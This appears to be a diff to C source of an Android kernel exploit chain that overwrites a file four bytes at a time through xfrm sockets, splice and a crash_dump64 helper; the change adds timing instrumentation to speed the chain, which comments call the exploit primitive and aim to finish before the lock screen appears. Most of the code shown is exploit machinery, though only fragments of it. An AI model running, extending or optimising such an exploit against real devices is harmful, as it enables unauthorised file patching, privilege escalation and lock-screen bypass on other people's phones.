@@ -4,6 +4,7 @@
 #include <string.h>
 #include <stdint.h>
 #include <unistd.h>
+#include <time.h>
 #include <fcntl.h>
 #include <errno.h>
 #include <sched.h>
@@ -288,8 +289,58 @@ static int add_xfrm_sa(uint32_t spi, uint32_t patch_seqhi) {
 
 #define DEBUG_SPLICE_HELPER 0
 
-static int do_one_write(int file_fd, off_t offset, uint32_t spi, int use_helper) {
+/*
+ * Where the native chain's time actually goes, split by phase.
+ *
+ * Boot ddf044b1 measured patch #2 at 2 326 ms for 1 648 four-byte writes -
+ * 1.41 ms each - and patch #1 at 1.10 ms each. 63% of a 3 846 ms native chain
+ * sits in one call site, and the owner's goal (finish before the keyguard is
+ * drawn, measured at 16 351 ms) turns entirely on which PART of that 1.41 ms
+ * is reducible.
+ *
+ * Three candidates, and only a measurement separates them: the two sockets,
+ * bind, two setsockopt, connect and pipe that do_one_write builds and tears
+ * down FOR EVERY FOUR BYTES and which are invariant across iterations; the
+ * clone+execl(crash_dump64)+waitpid that use_helper adds, once per four bytes;
+ * and the vmsplice/splice transfer, which is the primitive itself and is not
+ * ours to make faster.
+ *
+ * This records the split and changes nothing else. Four clock_gettime calls
+ * per write, a vDSO read of roughly 30 ns each, over 2 156 writes is under half
+ * a millisecond on a 3 846 ms chain - below the run-to-run spread it measures.
+ *
+ * It is a DIAGNOSTIC and it must stay one: nothing reads these numbers to
+ * decide anything, and a clock that fails leaves them at zero rather than
+ * failing a patch. AGENTS.md 3.6.1 - a probe whose worst outcome is anything
+ * but a useless reading is not a probe.
+ */
+struct WriteCost {
+    unsigned long long setup_ns;   /* sockets + pipe: what hoisting would remove */
+    unsigned long long helper_ns;  /* clone + execl(crash_dump64) + waitpid     */
+    unsigned long long total_ns;   /* the whole call, teardown included          */
+    unsigned int n;                /* writes measured, so the mean is derivable  */
+};
+
+/* 0 when the clock cannot be read, which makes a lost measurement read as a
+ * lost measurement instead of as a fast one. */
+static unsigned long long dfr_now_ns(void) {
+    struct timespec ts;
+    if (clock_gettime(CLOCK_MONOTONIC, &ts) != 0) return 0;
+    return (unsigned long long) ts.tv_sec * 1000000000ULL
+            + (unsigned long long) ts.tv_nsec;
+}
+
+/* A span is only added when BOTH ends were read and did not go backwards. */
+static void dfr_add_span(unsigned long long *acc, unsigned long long a,
+                         unsigned long long b) {
+    if (a != 0 && b > a) *acc += b - a;
+}
+
+static int do_one_write_inner(int file_fd, off_t offset, uint32_t spi,
+                              int use_helper, struct WriteCost *cost) {
+
     int ret = -1;
+    const unsigned long long t_entry = cost ? dfr_now_ns() : 0;
     int sk_recv = socket(AF_INET, SOCK_DGRAM, 0);
     if (sk_recv < 0) {
         PLOGE("socket");
@@ -326,6 +377,9 @@ static int do_one_write(int file_fd, off_t offset, uint32_t spi, int use_helper)
         PLOGE("pipe");
         goto out_close_2;
     }
+    /* Everything above this line is per-write setup that does not depend on
+     * spi or offset. It is the hoisting candidate, so it is the span. */
+    if (cost) dfr_add_span(&cost->setup_ns, t_entry, dfr_now_ns());
 
     uint8_t hdr[24];
     *(uint32_t *) (hdr + 0) = htonl(spi);
@@ -351,6 +405,7 @@ static int do_one_write(int file_fd, off_t offset, uint32_t spi, int use_helper)
         char buf2[18];
         snprintf(buf2, sizeof(buf2), "%lu", off);
 
+        const unsigned long long t_helper = cost ? dfr_now_ns() : 0;
         int pid = syscall(__NR_clone, SIGCHLD | CLONE_VFORK | CLONE_VM, 0, 0, 0, 0);
         if (pid < 0) {
             PLOGE("vfork");
@@ -415,6 +470,9 @@ static int do_one_write(int file_fd, off_t offset, uint32_t spi, int use_helper)
             }
         }
         s = 16;
+        /* Only the success path is accumulated: a failed helper aborts the
+         * whole patch, so its cost is not part of a chain's duration. */
+        if (cost) dfr_add_span(&cost->helper_ns, t_helper, dfr_now_ns());
 
         out_close_logpipe:
 #if DEBUG_SPLICE_HELPER
@@ -446,6 +504,25 @@ out_close_2:
     close(sk_send);
 out_close_1:
     close(sk_recv);
+    return ret;
+}
+
+/*
+ * Times the whole call, including the teardown the labels above perform.
+ *
+ * A wrapper rather than an accumulate-at-every-label, because there are four
+ * exit paths and the one that matters is the success path: an edit that adds a
+ * fifth label would silently stop counting, which is the measurement-shaped
+ * version of a gate enforced in one entry point (AGENTS.md 3.2).
+ */
+static int do_one_write(int file_fd, off_t offset, uint32_t spi, int use_helper,
+                        struct WriteCost *cost) {
+    const unsigned long long t0 = cost ? dfr_now_ns() : 0;
+    int ret = do_one_write_inner(file_fd, offset, spi, use_helper, cost);
+    if (cost && ret == 0) {
+        dfr_add_span(&cost->total_ns, t0, dfr_now_ns());
+        cost->n++;
+    }
     return ret;
 }
 
@@ -481,10 +558,11 @@ static int patch_file(const char *path, char *addr, size_t len, size_t foff, int
     LOGD("patch at offset %zu", foff);
     //REPORTLN("patch at offset %zu", foff);
 
+    struct WriteCost cost = {0, 0, 0, 0};
     for (int i = 0; i < len / 4; i++) {
         uint32_t spi = beginspi + i;
         off_t off = foff + i * 4;
-        if (do_one_write(file_fd, off, spi, use_helper) < 0) {
+        if (do_one_write(file_fd, off, spi, use_helper, &cost) < 0) {
             LOGW("do_one_write #%d at off=0x%lx failed", i, (long) off);
             close(file_fd);
             return -1;
@@ -498,6 +576,18 @@ static int patch_file(const char *path, char *addr, size_t len, size_t foff, int
     LOGI("wrote %d bytes to %s starting at 0x%x", len, path, foff);
     //REPORTLN("\nwrote %d bytes to %s starting at 0x%x", len, path, foff);
     REPORTLN("patched %zu bytes", len);
+    /* Microseconds, because the marks are milliseconds and the per-write mean
+     * is a fraction of one. `rest` is transfer plus teardown - the part that is
+     * the exploit primitive and not our bookkeeping. */
+    if (cost.n > 0) {
+        unsigned long long rest = cost.total_ns > cost.setup_ns + cost.helper_ns
+                ? cost.total_ns - cost.setup_ns - cost.helper_ns : 0;
+        REPORTLN("[DFR][WRITECOST] n=%u helper=%d total_us=%llu setup_us=%llu"
+                 " helper_us=%llu rest_us=%llu mean_ns=%llu",
+                 cost.n, use_helper, cost.total_ns / 1000, cost.setup_ns / 1000,
+                 cost.helper_ns / 1000, rest / 1000,
+                 cost.total_ns / cost.n);
+    }
     // not close, hold it
     // LOGD("leaked fd %d", file_fd);
     close(file_fd);
